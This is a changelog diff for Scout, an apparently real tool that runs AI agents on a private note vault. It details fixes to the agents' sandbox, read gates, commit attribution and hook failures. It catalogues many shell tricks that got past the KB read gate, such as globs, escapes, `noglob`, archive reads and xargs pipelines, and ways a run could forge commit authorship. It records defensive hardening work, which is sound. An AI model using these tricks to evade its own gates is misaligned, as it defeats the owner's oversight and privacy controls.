+  now judged by the path the shell hands over, a recursive one by whether its root holds the KB; a copy
+  *into* the KB stays allowed (it reads nothing out of it), unless tar pipes the files through a program. A
+  program's path is read as written (no glob or `~`, and no `$` but one the shell fills in first, as in
+  `sed "r $D/x.md"`); one it builds at run time, and the script a `sed -f` or `awk -f` file holds, is allowed
+  and recorded as a `kb_read_gate.unresolved_read` of the new kind `program_path` (`DENY_UNRESOLVED_READS`
+  denies it instead). That holds for every perl and awk construct that opens, lists, reads or runs something
+  (perl's `open`, `sysopen`, `opendir`, `glob` and `<*.md>`, `do`/`require FILE`, `readpipe`, File::Copy,
+  `system`/`exec`/backticks/`qx`, `@ARGV`; awk's `getline <`, `| getline`, `system()`, `print | cmd`,
+  `ARGV[…] =`, `-f`): an argument that isn't literals (a `sprintf`, `join`, a function, `sub()` on the
+  variable, an escape the gate doesn't decode) is recorded, never silent. Each language's escapes are decoded
+  as it decodes them (awk's `\ooo` and `\xHH`; perl's `\x{…}`, `\N{U+…}`, `\o{…}`, `\c`), and perl's `.`
+  joins literals, so `"kn\x6fwledge-base/a.md"` is denied. What moves where perl looks for a relative file
+  counts too: a folder put in `@INC` (`-I`, `-Mlib=`, `use lib`, `push`/`unshift @INC`, `@INC = …`,
+  `PERL5LIB`/`PERLLIB`) is read, and a relative `do`/`require` file is looked for in each; `chdir DIR` puts
+  every later relative path under it. A perl program from a file or stdin (`perl x.pl`, `-x`) is recorded as
+  `program_path`, as `awk -f` is. `printf`/`echo` words read by a `while read` loop are judged as the paths
+  they name. `join`, `expand`, `look`, `shuf` and
+  the other text utilities the reader list lacked are readers too. `cat "$(cat <<'EOF'` … `)"` is judged by
+  the path its here-document holds (it was refused as naming too many files), and an unquoted
+  here-document's `$(…)` sees the variables set before its command (`X=kn; cat <<EOF` with
+  `$(cat ${X}owledge-base/a.md)` was only recorded as unresolved). A lister's output read through a
+  substitution or a loop (`cat $(find .)`, `for f in $(find .)`, `find . | while read f; do cat "$f"`, and
+  the same with `rg --files` or `git ls-files`) is judged by the folders it lists, as an `xargs` lister is:
+  denied from `action-items/`, and allowed from a folder holding no note, with nothing recorded as
+  unresolved any more. The shell pre-filter sends `diff -r`,
+  `pax`, `zip`, `cpio`, `ditto`, `scp`, `gzip`, `zstd` and `lz4` calls on to the gate.
+- **The KB read gate reads a command word as zsh runs it** (`hooks/prefilter.sh`,
+  `engine/scout/kb/raw_read.py`, `engine/scout/kb/live_run.py`). A scheduled run could read knowledge-base notes
+  in ways the gate missed (found by the #820 and #822 security reviews under real `zsh -f`):
+  - zsh's precommand modifiers and other launchers: `noglob grep -r TODO .`, `nocorrect …` and
+    `noglob cat knowledge-base/a.md` were judged as a program called `noglob`. `noglob`, `nocorrect`, `nohup`,
+    `gstdbuf`, `xcrun` and `arch` are now prefixes like `sudo`. A prefix's options are read getopt-style
+    (`exec -la x cat …`, `stdbuf -oL`), with the values `exec -a`, `caffeinate -t`/`-w`, `env -P`,
+    `xcrun --sdk` and `arch -arch` take. `env -S 'cat …'` is judged as the command it runs, as `sh -c` is. A
+    prefix or program spelled with quotes (`no''glob`, `c''at`) is read without them.
+  - A quote or backslash inside the command word (`gr''ep -r TODO .`, `g\rep -R TODO`, `fi''nd . -exec cat {} +`),
+    a backslash-newline that joins a word (`ca\<newline>t knowledge-base/a.md`, `gr\<newline>ep -r TODO .`, which
+    main let through too) but never a comment (`true # \<newline>cat context/x.md` runs cat, as zsh ends a comment
+    at its raw newline), and ANSI-C quoting (`$'gr\x65p' -r TODO .`). The shell pre-filter now sends any of them
+    to Python, which judges the word unquoted, joined and decoded, as well as the command as written. A command
+    with an apostrophe inside a word (`-m "don't"`) now starts Python too; it is still allowed.
+  - Reads of what an archive holds, which no file name shows: BSD grep's `-Z`, ugrep's `-z`, `rg -z`,
+    `--decompress`, `zgrep` and `zcat` and their kin, and the archive tools (`unzip -p`/`-c`, `funzip`, `zipgrep`,
+    `tar`/`bsdtar -xO` and `@archive`, `7z e|x -so`, `ditto -x`, `cpio -i`, `pax -r`, and `gunzip -c` or
+    `gzip -dc`). An archive in the vault, or one whose path the gate can't place (stdin, `$VAR`, a glob, a link it
+    can't resolve), is denied, since its members can't be named; one outside the vault is allowed. It is placed
+    by its real path, as a `cat` operand is, so a link into the vault counts as in it. In the vault, only
+    `<stem>.<ext>.<compression>` (`app.log.gz`) is read as one plain file; `kb.gz` or a tarball with no suffix may
+    be an archive. A recursive decompressing search of a vault folder, and an archive tool fed by `xargs`, are
+    denied. A file filter that lets compressed files or archives through (`grep -rZ --include='*.gz'`) no longer
+    keeps a vault-root search out of the KB.
+  - Archives written from notes by the tools the copy and archive readers don't model: `7z a` reads its inputs as
+    a recursive read's roots, and `unzip`, `zipgrep` and `7z` naming a KB path read a note. (tar, zip, pax, cpio,
+    ditto and the compressors are judged as copies and archives are, writes into the KB included.)
+- **The knowledge graph never follows a symlink out of the vault** (`engine/scout/kb/ontology.py`,
+  `engine/scout/kb/file_walk.py`). `KnowledgeGraph.load` walked the KB with `Path.rglob`, so a
+  symlinked note, or a note in a symlinked folder, became an entity for every reader (`elsewhere`
+  included), even when the link pointed outside the vault or at a plumbing file no reader lists, and
+  `kb query`/`kb stats` counted one more entity than `kb files` listed. The graph now takes its notes
+  from the engine's file index walk, the one `kb files` and the privacy index use: no symlink is
+  followed, `.git` and other plumbing are left out, and notes are walked sorted by path rather than
+  in the disk's order. Found by the RelateDB Phase 1a privacy review.
+- **`kb structure` walks project folders the same way** (`engine/scout/kb/structure.py`). A trim
+  never moves detail into a symlinked note (the move would land in the link's target), a linked
+  project folder or front page is not a project, and a rebuild never runs over a folder holding a
+  linked note or folder (it could read or write the target, which no label covers): a shared page
+  falls back to a trim, and an unshared one is held back as `share_blocked`.
+- **A scheduled run may use `git check-ignore` and `git check-ref-format`** (`engine/scout/kb/git_allow.py`). The
+  50-run gate replay showed a run asking `git check-ignore -q <path>`, refused as "git form not allowed in a run".
+  Both print names only: `check-ignore` the paths given and, with `-v`, the rule that matched (file, line,
+  pattern), never a file's content; `check-ref-format` reads no file. `check-ignore` takes `-q`/`--quiet`,
+  `-v`/`--verbose`, `-n`/`--non-matching`, `--stdin`, `-z` and `--no-index`, and its paths are names, as
+  `ls-files`'s are; what `--stdin` is fed is judged where it comes from (`< note.md` is a read of the note).
+  `check-ref-format` takes `--normalize`, `--allow-onelevel`, `--no-allow-onelevel`, `--refspec-pattern` and
+  `--branch`. `git check-attr` stays refused: it prints the words of an attributes file's matching lines, and git
+  follows a link at `info/attributes`.
+
+### Security
+- **A Gemini CLI run can't write the `.env` files Gemini CLI loads** (`engine/scout/agent_runtimes/gemini.py`).
+  Gemini CLI reads a `.env` from the vault, every folder above it and the home folder, and one there can send
+  its requests to another endpoint. Its sandbox paths protect them all; Claude Code's profile is unchanged.
+
+### Performance
+- **A delegate mirror sync is much faster on a large vault, and builds the same mirror**
+  (`engine/scout/delegate_mirror.py`, `engine/scout/kb/outbound.py`). Three changes:
+  - **One combined matcher.** Finding which hidden notes a file names used to search every note's
+    pattern in turn; one pass over the text now finds where any hidden name could start, and only
+    those notes' patterns run there. The matching rules (word edges, case folding, accents, the
+    shortest term) are unchanged.
+  - **A narrower memo key.** A file's scan is reused while the names, aliases, titles, paths and
+    quotes it was scanned against are the same, so editing a hidden note's body (a daily note, say)
+    no longer makes the next sync rescan every visible file. Renaming a hidden note, or adding an
+    alias or title, still does.
+  - **Scans across cores.** Text files are scanned in up to 8 processes when there are 200 or more
+    to scan; `SCOUT_DELEGATE_SCAN_WORKERS=1` keeps it in one. The results are applied in the same
+    order as before, so the commit tree is the same.
+  - The first sync after updating scans everything once, since the memo was made by other code.
+
+### Documentation
+- **The repository has a social preview image and a place for questions.** `docs/assets/github-social-preview.png`
+  (1280×640, rendered from the `.svg` beside it) is the card GitHub shows when someone shares a link to the
+  repository. Questions and ideas now go to GitHub Discussions: the README's community table lists it, and a new
+  `.github/ISSUE_TEMPLATE/config.yml` points the "New issue" chooser at Discussions Q&A and Ideas, and at the
+  security policy for vulnerabilities.
+- **The project site has a long-form analysis of Scout's own mistake log** (`docs/writing/mistake-log-analysis.html`). It classifies all 297 entries logged from April to November 2026 against a fixed rubric: root causes, who caught each mistake, how many fixes held, the silent failures, and the parts that don't flatter the project. Charts are plain HTML and CSS and work in both themes. The home page links to it from the self-editing section and the footer.
+- **The site has a sitemap** (`docs/sitemap.xml`) for search engines, and an IndexNow key file so new pages can be submitted to Bing and the other IndexNow engines.
+
+## [0.18.24] - 2026-11-25
+
+### Added
+- **A delegate can see past `privacy.sync_only`** (`engine/scout/kb/privacy.py`, `engine/scout/delegate_mirror.py`).
+  `sync_only` is the allowlist for what reaches Agnes, and every delegate mirror kept to it too, so an agent
+  of your own got only the Agnes folders. Set `privacy.delegates.<id>.ignore_sync_only: true` to let that one
+  delegate's mirror see the rest of the vault. Like `include_private`, it counts only when written exactly
+  `true`, and only when both `scout-config.yaml` and its committed version say so. Local-only paths and the
+  phone inbox still never go, a private note still needs `include_private: true`, and other delegates and
+  Agnes keep the allowlist.
+- **The groundwork for Antigravity CLI runs** (runtime-agnostic Phase 2A; `engine/scout/agent_runtimes/antigravity.py`,
+  `scripts/spikes/agy-launchd-login.sh`). An `antigravity` adapter skeleton gives where agy lives, its version and
+  its run-sandbox paths. Its data folder is the only thing a run may write under `~/.gemini`, never its hook config,
+  and inside that folder never `builtin/`: agy loads the skills and plugins there into every later session
+  (`engine/scout/sandbox/profile.py`, `AGENT_DATA_REDENY`). The adapter isn't registered yet, so no slot can choose
+  it. Kernel tests pin, under the run profile, agy's data folder as writable and its gate config, `builtin/` and
+  binary as not. A spike script prints a one-shot launchd job, for the owner
+  to load by hand, that checks agy's sign-in from launchd.
+- **`scoutctl lab` reads and writes research threads, and `kb lint` checks them** (`engine/scout/lab/`). A thread is a markdown folder in the vault: a front page, questions, experiments and a timeline. `lab list` and `lab show --json` (schema_version 1) report them; the owner and run verbs comment, answer questions, record evidence, plan experiments and file proposals. Writes take a vault-wide lock and replace files atomically, and never commit. The new `lab-format` lint check reports malformed lab files. Limits sit under `lab:` in `scout-config.yaml`.
+- **The run broker runs experiments in a sandbox with a metered model budget** (`engine/scout/lab/runner.py`, `engine/scout/sandbox/broker.py`). The `experiment` verb is off until the owner sets `"experiments_enabled": true` under `"lab"` in the broker's `config.json`. It runs only a plan committed at least `notice_hours` ago that was started, isn't vetoed and isn't held by an unanswered owner comment, within the run's count and cost cap. The script runs as committed under a macOS sandbox: it writes only its own folder, reaches the network only through the meter, can't read private notes, other experiments or the broker's queue, and is held to process, open-file and byte limits. `lab veto` works on a planned or running experiment and records the veto first in the owner's `lab-vetoes.jsonl`, which a run can't write.
+- **Lab privacy.** A private thread's files each say `visibility: private`, and `lab.md` never names one. Everything under `knowledge-base/lab/*/experiments/*/` is private by path (a new `visibility_forced_private` list an overlay can't change); `lab show` and `lab list` leave out experiments the reader can't see, and count them.
+- **Run health says when a slot ran on Claude Code instead of the runtime set for it** (#652 S7;
+  `engine/scout/health.py`, `templates/run-*.sh.tmpl`, `templates/scripts/run-outcome.sh.tmpl`). When the runner
+  can't resolve a slot's agent runtime, it still falls back to claude-code, and the run's ledger row now records
+  `agent_runtime_fallback: resolve_failed`. Until a later run of that slot resolves its runtime, run health shows the
+  yellow finding `agent_runtime.fallback`, naming the slots and how to see the error. Before, only the run log said so.
+
+### Changed
+- **The shell stage of the tool hooks moved out of `hooks/hooks.json` into `hooks/prefilter.sh`**, with no
+  change in which calls reach Python. Each hook's pre-filter (the part that decides, in the shell, whether
+  `scoutctl hook <name>` starts at all) was a one-line command inside the JSON; the `kb-read-gate` one for
+  `Grep|Glob|Bash` was 4,105 characters. They are now named filters in one POSIX script. Each
+  `hooks.json` entry is a small wrapper: it runs `/bin/sh "${CLAUDE_PLUGIN_ROOT}/hooks/prefilter.sh"
+  <filter> "${CLAUDE_PLUGIN_ROOT}/engine/bin/scoutctl" hook <name>`, hands on the script's verdict
+  (below), and otherwise starts `scoutctl hook <name>` itself, or, for a gate in a run whose script
+  was killed, blocks the call.
+  - The Bash pattern is built from one commented alternation group per concern (run identity, KB globs,
+    recursive reads, detaching, hook-skip forms, writers, protected paths, secrets, the delegate inbox).
+    The old pattern held one 1,117-character block twice; the copies were identical runs of whole
+    alternatives, so one was dropped.
+  - The PATH filter and the vault walk, repeated in every entry before, are written once.
+  - The script's own exit code is never trusted: a syntax error exits 2 (a hook's "block", for an
+    owner too) and an empty, comment-only, NUL-filled or no-op copy exits 0 (a hook's "allow", in a
+    run too). Every filter ends with exit 200 + the hook's code, and each entry hands on only such a
+    verdict. If `prefilter.sh` is missing, empty, cut off, broken or does nothing, the entry starts the
+    Python hook directly, exactly as with no script; so a broken copy costs time and never a check, and
+    never blocks an owner. If it is killed mid-way, a gate entry (`kb-read-gate`, `kb-write-gate`,
+    `outbound-gate`, `mcp-tool-gate`) blocks a run's call (exit 2) rather than hand Python a payload
+    that may already have been read; an owner's call goes to Python.
+  - **Fixed: a run whose PATH lacked `cat`, `grep` or `tr` let every Bash call through unjudged**, and a
+    `grep` error counted as "no match". The filters now take their tools from `/usr/bin` or `/bin` first,
+    and any tool status other than 0 or 1 sends the call to Python (or, when the payload itself can't be
+    read, blocks a run's call).
+  - A hook started with its stdin closed is blocked at once in a run, instead of `cat` waiting forever
+    on the pipe that took fd 0.
+  - CI's `plugin-lint` now runs shellcheck on `hooks/prefilter.sh`.
+  - The run-only entries test for a run before anything else, so an owner session's call now leaves
+    without starting any program (before, it filtered PATH first).
+  - The filters now always run under `/bin/sh`, whatever shell Claude Code starts hooks with.
+  - `engine/tests/unit/test_hook_prefilter_differential.py` runs the old commands (kept as
+    `engine/tests/fixtures/hooks/hooks-inline-f3d30663.json`) and the new ones over every string the gate
+    tests use plus the forms the `description` names, under each reader, in and out of a vault, with
+    Python succeeding and failing, and requires the same exit code, output and Python start for each.
+- **The agent-runtime interface is ready for a second runtime** (#652; `engine/scout/agent_runtimes/`). A Claude Code
+  run starts the same way: its argv, working directory, gate probe call and sandbox profile are what they were. Its
+  environment gains only an empty `SCOUT_AGENT_RUNTIME_FALLBACK`, and the rows of runs skipped at the gate probe or
+  the sandbox now name their runtime.
+  - **The launch environment.** A runtime that isn't Anthropic's (by its registered id, not by what its adapter
+    says) gets only an allowlist of the runner's environment: `PATH`, `HOME`, the account and locale, `XDG_*`,
+    git's per-run `GIT_CONFIG_*` and `SCOUT_*` (`base.NON_ANTHROPIC_ENV_ALLOW`). So no `CLAUDE_CODE_OAUTH_TOKEN` or
+    other `CLAUDE_*`/`ANTHROPIC_*` variable, no cloud or GitHub credentials, and no `SSH_AUTH_SOCK`. An adapter can
+    remove more and add its own (`Launch.env_unset`, `Launch.env`), never an Anthropic one, and can name a
+    working directory (`Launch.cwd`).
+  - **The run timeout travels in the request** (`RunRequest.timeout_s`), so `exec` no longer asks the limits itself.
+  - **Each runtime brings its own gate probe and sandbox paths.** The runners now resolve the runtime before the
+    gate probe, and pass any runtime other than claude-code to `scoutctl gates probe --runtime` and
+    `scoutctl sandbox profile --runtime`. The probe passes only when that runtime's adapter has proven every hook
+    capability a run on the vault needs. The sandbox adds the adapter's protected trees and the folders under them
+    that its CLI must write (`sandbox_paths`). A folder it asks to write can't be a file, must lie inside one of
+    its own protected trees, and may not hold, or sit inside, any of Scout's protected paths. Inside another agent
+    CLI's home folder (`~/.codex`, `~/.gemini`, …) the only writable folders are the exact data folders the profile
+    lists for that runtime id (`profile.AGENT_DATA_DIRS`, so far agy's `~/.gemini/antigravity-cli`), whatever the
+    adapter says, and every CLI's hook and config files (`settings*.json`, `config.toml`, `hooks.json`, `hooks/`,
+    `mcp*.json`) stay denied under them. Otherwise the profile isn't built and the run is skipped.
+  - **An adapter can't declare a hook capability**: only a probe proves those, so registering one that does fails.
+    The `claude-code` id can't be taken by another adapter.
+  - **Claude-specific code left the shared modules.** `check`'s interactive shortcut is the adapter's
+    `interactive_host`, `limits` names `registry.BUILTIN_DEFAULT`, and `caps_own_spend` is now worked out from the
+    adapter's `declared_capabilities` (`budget_cap`) instead of being a second flag.
+  - **The owner's stores have their own protection label.** A write to provider consent, run limits or the other
+    stores in `~/.local/state/scout/` is refused as "the owner's Scout settings", not "Scout's engine".
+
+### Fixed
+- The changes map no longer takes a run's word for who made a commit. A scheduled run could commit a brain or driver edit with any subject (`fix: …`, `Revert "…"`, `scout-update: …`), and the map filed it as the owner's own work: untested, and never offered for undo. A run's commits are now recorded outside the run, in the owner-only store (`run-commits.jsonl`, which a sandboxed run can't write), and the map puts them in the run's lane whatever their subject. A run whose mode names no lane (manual, respond, a custom slot) gets the new tested `run` lane. Commits from before this release are still classified by their subject prefix.
+- With the run's brokers on (Phase 1d), the commit broker records each commit it makes, exactly: the run has no other way to commit, and the owner's own commits, in a worktree or the vault's own checkout, stay the owner's. `scripts/git-safe-commit.sh` (a managed script) now names the commit it made, found by a reflog tag of its own, as its last line of output, and says when a failed commit left HEAD where it was; a broker commit that may have landed but can't be named (the helper stopped, or failed after committing) makes the run's commits be worked out from git as below, as does a run whose wrapper kept the earlier sandbox profile after all; `/scout-update` re-renders it, and until then the broker can't name its commits, so those runs are attributed from git as below.
+- A run without its broker (Phase 1c, or the sandbox off) can rewrite the vault's git dir, so for it `scoutctl sandbox verify` works out the run's commits from git as a best effort that isn't sound against a run doing so: it fails closed where it can tell, and run health says when a run was attributed this way. Automatic rollback acts only on commits the broker recorded. A run whose commits couldn't be recorded at all shows in run health as an integrity check that didn't run, and `scoutctl changes scan` reads back the last 14 days of recorded run commits, so moving the scan's watermark or emptying `changes.jsonl` can't hide them.
+- Run health now says when a vault is a shallow git clone (`changes.shallow_vault`): the changes map can't walk a shallow vault's history, so it can't tell Scout's commits from yours there. `git fetch --unshallow` fixes it.
+- **The post-run integrity check no longer blames a run for another session's commit, and never writes onto another session's branch** (`engine/scout/sandbox/integrity.py`). An owner session that fast-forwarded the vault's `main` mid-run with an approved `.claude/settings.json` change got a "restore" commit on `main` and on every `claude/*` branch other sessions had just made from it, and run health turned red (`run.integrity_restored`).
+  - Under Phase 1d (the enforced sandbox with the broker's tightened profile, which leaves the commit broker as the run's only way into git), a protected file is the run's only if a commit the run-commit ledger names touched it (any row, however sure it is). Anything else that changed during the run is one "left alone" log line, not a restore and not a finding. That covers branches and worktrees made during the run, and the index after an owner merge in the vault's checkout. A protected file the run's own commit touched is still put back, even under a later owner commit or a forged author, and health turns red as before.
+  - Without that record (Phase 1c, sandbox off, or a commit the broker started without recording it), the check stays conservative, as before.
+  - In both cases a restore commit is never written onto a branch another work tree has checked out now, including one it is rebasing or bisecting on a detached HEAD. Such a branch is reported as still holding the change (`unrestored`, health red), and the log names the worktree and the paths to check. The vault's own branch is always put back.
+  - The health finding and the "Resolve with Claude" prompt for a change still held now say which case it is: a branch another session has checked out (find the commit there and `git revert` it; `git reset --hard` or `git stash` keeps the bad file), a tag or the stash. Before, they only mentioned a tag or the stash.
+- **`ag`, `ack`, `fd` and `ugrep` from the vault root are KB reads** (`engine/scout/kb/raw_read.py`, `hooks/hooks.json`; follow-up to #541). The `kb-read-gate` hook and the eval's `privacy_hygiene` check already flagged these tools when given a KB path, but a search with no path from the vault root or above (`ag x`, `ack x`, `fd . -X cat`, `ugrep -r x . --include='*.yaml'`) was allowed, and the hook's shell pre-filter didn't send them to Python. They are now judged like `rg` and `grep -r`: `ag` and `ack` search recursively by default, `fd` lists names (and reads contents when given `-x`/`-X`), and `ugrep` with `-r` reads like `grep -r`. A search given a folder outside the KB (`ag x scripts`, `fd x --search-path scripts`) or filtered to code (`fd -e py`, `ugrep -r x . --include='*.py'`) is still allowed. `ag`'s `-G` and type flags (`--python`) aren't read as filters yet, so `ag -G '\.py$' x` from the vault root is denied.
+- **A value flag before the pattern no longer hides a vault-root search from the `kb-read-gate`** (`engine/scout/kb/raw_read.py`, `hooks/prefilter.sh`; follow-up to #541). `ack -t markdown TODO`, `ugrep -rO md TODO`, `fd --newer 1d people` and `ag -W 80 TODO` read the flag's value as the pattern and the pattern as a folder outside the KB, so they were allowed from the vault root. The gate now reads short-flag clusters the way the tools do (`-rO md`, `-epy`) and knows more value flags for each tool. Other fixes in the same change:
+  - ugrep's `-3` and `--depth=N` count as recursive, and its `-g`, `-O` and `-t` filters are read as comma-separated lists.
+  - fd's `-C` is a base directory, and an exec command ends at `;`.
+  - `ug`, `ug+`, `ugrep+`, `fdfind` and `ack-grep` are judged as the tools they run, and the shell pre-filter sends them to Python.
+  - fd always counts as a lister when it feeds `xargs`. So do ag, ack and ugrep when they print file paths (`ag -g`, `ack -f`, `ugrep -l`). For example, `fd . | xargs cat` run from `action-items/` reads `context/`.
+  - The file a flag opens counts as read: `grep -f`/`--file`, `sed -f`, `awk -f`, `jq --from-file` and `ack --files-from`, so `grep -f k*/note.md docs/a.md` is denied. A value attached to `-e` (`grep -eTODO k*/…`, `sed -n -e'1,20p' k*/…`) is read as the pattern, so the KB file after it is judged.
+  - The gate's operand reader (`read_operands`) and its recursive-read check now share this one parser, so they agree on what a value flag takes.
+  - ugrep's filters read the way ugrep reads them. An entry starting with `!` or `^` excludes (`-O '^py'`, `-g '^*.py'`), so it never narrows the search. A `-t` type matches by its first letters (`-t mark` is markdown). `-J`, `-K`, `--range` and `--depth N` take a value.
+  - ack's `--type=noTYPE` excludes a type, so it doesn't narrow the search.
+  - fd's exec flag counts inside a cluster or attached: `fd -Hx cat`, `fd -xcat`, `fd -x=cat`.
+  - grep's `-r` counts inside a cluster with a count, as in `grep -rnA3 TODO` and `grep -r3 TODO .`.
+  - A filter to code is still allowed: `ack -t python`, `ugrep -rO py`.
+  - These no longer count as KB reads: `ag -V`, `fd -V`, `fd -h`, `ag --list-file-types`, `ack --help-types`, `fd -epy x` and `ag --context 3 x`.
+- **`kb lint` now checks a file replaced by a symlink, and reports a symlink that points outside its own share** (`engine/scout/kb/git_io.py`, `engine/scout/kb/lint_privacy.py`; #606). A type change (git status `T`, a regular file replaced by a symlink or the reverse) was left out of the staged-file list, so no check looked at it. It is now listed and checked like any modified file. A staged symlink is also checked against its target: a shared link that points at a private note, a file no share covers or one shared with fewer people, and any link that uploads but points at a local-only path or outside the vault, is reported. A scheduled run's commit is blocked (`privacy-widening`); the owner gets a warning (the new `link-leaves-scope` check). A link inside a local-only path stays home, so it may point anywhere. The target is matched against the files in the commit without regard to case or Unicode form, a chain of links (or a link through a linked folder) is followed to its end, and "local-only" means everything repo sync keeps home, secret files and this computer's own files included. A link in a run's commit that points at nothing in the commit, or loops, is refused. So is a target that backs out of a name with `..` (`a/../b`), and one at a name two files share but for its case. A scheduled run may no longer turn `scout-config.yaml` or any other settings file (a file at the top of the vault or in a dot-folder, or any `.yaml`, `.yml`, `.json` or `.toml`) into a symlink, or a linked one back into a file: git stores the link as its target's name while Scout reads the file behind it, so the run could change the privacy policy unseen. The owner is warned when `scout-config.yaml` is a symlink. A run is also refused when it adds or renames a settings file under a name that differs only in case from the usual one or from one already in the vault (`Scout-Config.yaml`), when it takes `scout-config.yaml` out of the commit while the file is still on this computer, and when it adds or changes a gitlink (a submodule's entry). The owner gets a warning for the first and last (the new `settings-file-replaced` check), and a gitlink no longer stops the lint with an error.
+- **The size and line lint now treats `x.MD` as a note** (`engine/scout/kb/lint_config.py`; #605). The privacy checks, the classifier, repo sync and the Agnes mirror already ignored the case of `.md`; the size, long-line and diary checks still skipped a note whose suffix was upper case.
+- **`cat <&3` is no longer refused as a detached command in a scheduled run** (`engine/scout/kb/live_run.py`; #618). The run gate read the `&` of a descriptor duplicate (`<&3`) as a background `&`. `cmd &` and `cmd & disown` are still refused, and so is a `&` that follows an escaped `\<`, `\>`, `\|` or `\&`. An escaped `\&` itself is a letter and is allowed.
+- **A scheduled run's shell read of a KB note is judged by the path the shell hands the reading command**
+  (`engine/scout/hooks/kb_read_gate.py`, `engine/scout/kb/live_run.py`, `engine/scout/kb/raw_read.py`). The KB
+  read gate used to deny only a KB path it could see in the command's text, so `cat k*/x.md`, `cat */a.md`,
+  `ls k*`, `K=knowledge; cat ${K}-base/x.md`, `cat $'knowledge\x2dbase/x.md'`, `cat kn{o,}wledge-base/x.md`,
+  `printf 'knowledge%sbase/x.md' - | xargs cat` and `cd action-items && cat context/x.md` got through, and so did
+  a KB path spelled out after a quoted `\|` or `;` (`grep -n "a\|b" knowledge-base/x.md`,
+  `sed -n '/x/{=;p;}' knowledge-base/x.md`). Now each file a reading command (`cat`, `ls`, `grep`, `head`,
+  `sed`, …) reads, and each input redirect, has its brace lists expanded, the command's own variables put in
+  (inside `$(…)` too), `$'…'` decoded and its globs matched from the folder it runs in, under the existing
+  glob budget (over the match cap or the time limit, the call is refused). `xargs` reads what `echo` or
+  `printf` prints, or the files under what `git ls-files`, `find`, `grep -l` or `rg -l|--files` lists, so
+  `git ls-files scripts | xargs rg x` stays allowed and `find . | xargs cat` doesn't. A match in
+  `knowledge-base/` or `action-items/context/` is denied. Words are read the way zsh, the shell runs use,
+  reads them: a comment is dropped (`cat x # it's` no longer hides the rest), `**/` recurses, `(a|b)`
+  alternation counts as a brace list, `~+`, `${X:-y}` and `${X%y}` are worked out, and a `$` inside a glob
+  bracket is a character. A command the gate would have to guess at (an unclosed quote, a nested or
+  substituted `(…|…)` group, a variable with more than 256 values) is refused. A KB *folder* counts only for a
+  reader that reads folders (`ls` without `-d`, `tree`, `find`, `rg`, `diff`, `grep -r` …), so
+  `cat action-items/*` and `ls -d */` pass. A quoted character is literal (`cat "k*/a.md"` reads a file named
+  `k*`) and `~-` follows the command's own `cd`; the secret-path check reads quoted characters literally too,
+  so a quoted regex (`grep -o "projects/(a|b)[^/]*/[^/]*\.md" file`) is no longer refused as too many paths. A
+  read whose path the gate can't work out (a command
+  substitution, a backtick, a variable the command doesn't set, `xargs` input from any other command) is
+  allowed for now and recorded as a `kb_read_gate.unresolved_read` event naming only its kind
+  (`command_output`, `unset_variable`, `xargs_input`) and the run's mode, never the command or the path;
+  `DENY_UNRESOLVED_READS` in `kb_read_gate.py` denies them instead, as an unresolved write already is. A
+  `$(date +FORMAT)` that prints no `/`, with or without a `TZ=` for the call, counts as any one name, so
+  `action-items/action-items-$(date +%F).md` is allowed with nothing recorded and
+  `knowledge-base/$(date +%F).md` is denied.
+- **Research Lab experiments: the account's home is protected even when HOME points elsewhere.** An experiment script started with a HOME of its own still can't read the account's home folder or its credential stores, and a veto recorded under either home now stops the experiment.
+- **The `restrict_tools` gate no longer lifts every restriction when the engine can't start**
+  (`hooks/prefilter.sh`, `hooks/hooks.json`). Claude Code lets a PreToolUse call through when its hook
+  exits with anything but 0 or 2, so a `scoutctl` that couldn't start (no venv, a shim naming a missing
+  interpreter, a Python crash before the gate, an engine half-replaced mid-upgrade: exit 1, 126, 127 or a
+  signal) let every MCP call through silently, including the ones `restrict_tools` exists to stop. The gate
+  itself always exits 0, so any other exit now means it did not run, and the call is blocked (exit 2,
+  saying to run `/scout-update` or `scoutctl bootstrap doctor`) in a session that may be in a vault:
+  `SCOUT_DATA_DIR` set, or a `scout-config.yaml` at or above the payload's `cwd`, by the same rule the
+  Python entry uses. A `cwd` the shell can't read for certain (none, empty, relative, or holding a JSON
+  escape) counts as in a vault. Outside any vault, and for a payload that isn't an MCP call, the hook still
+  exits 1 and the call goes through, since `hooks.json` applies to every session on the machine. If
+  `prefilter.sh` is missing or broken too, the `hooks.json` entry does the same on `SCOUT_DATA_DIR` and its
+  own working directory. Sessions that never start the engine (outside a vault, or in one without
+  `restrict_tools`) run exactly as before; where the engine does start, the shell adds one read of the
+  payload ahead of it.
+- **The `restrict_tools` gate now applies when the hook runs outside the session's vault**
+  (`hooks/prefilter.sh`). The shell stage decided whether to start the gate by walking up from the hook
+  process's own working directory, while the gate itself goes by the session's `cwd` in the payload. A
+  session whose `cwd` was in a vault that uses `restrict_tools`, with the hook started from a folder
+  outside every vault (or in another vault without the key), left the shell without the gate ever
+  running, so its restrictions weren't enforced. The shell now finds the vault from the payload's `cwd`
+  too, checked as written and with its symlinks resolved, with `SCOUT_DATA_DIR` still first, and starts
+  the gate whenever it can't read that `cwd` for certain (none at the top level, not a string, empty,
+  relative, holding a JSON escape, or a folder it can't enter). The reverse case no longer starts the gate
+  for nothing. Outside every vault it still decides without starting Python, at the cost of one read of
+  the payload and one `grep`.
+- **The outbound check, the KB privacy label and the shared-read record find an owner session's vault
+  the same way** (`hooks/prefilter.sh`). Each of these used the hook process's working directory too, so
+  an owner session in a vault, with the hook started outside it, skipped the outbound warning, the
+  `[private]` label on a KB note it read, or the record `check-outbound` uses to recognise shared notes.
+  Scheduled runs were not affected: they always reach Python.
+- **A run's Bash call that only names a KB path after the shell expands it now reaches the KB read gate**
+  (`hooks/prefilter.sh`). The shell pre-filter let `cat k*/projects/a/a.md`, `K=knowledge; cat ${K}-base/x.md`,
+  `cat "$(printf …)"` and `less $HOME/…/kn*` through without starting the Python gate, because their text
+  spells no KB path. In a scheduled run, a command now goes to Python when it has a glob character, a `$`
+  (other than `$?`, `$#`, `$!`, `$$`), a backtick, a brace list (`kn{o,}wledge-base`), a leading `~`, an
+  absolute path, a `(` (zsh reads `kn(o|)wledge-base` as alternation), `xargs` or `parallel`, or a `cd`
+  into `action-items/` (in any letter case, quoted or escaped: `cd 'action'-items`, `XARGS`); when its cwd is in or under `action-items/`; or when it names a KB folder in another
+  letter case (`KNOWLEDGE-BASE`, the same folder on macOS's default disk). Owner sessions are unaffected: they
+  leave before the filter runs. A launcher called by its full path (`/usr/bin/nohup`, `/usr/bin/env -i`) and
+  `git -C $R $SUB` now reach Python too, which denies them. The Python gate does not yet deny the glob and
+  expansion forms themselves: it judges a read by the path its words spell, so this change is the first of two.
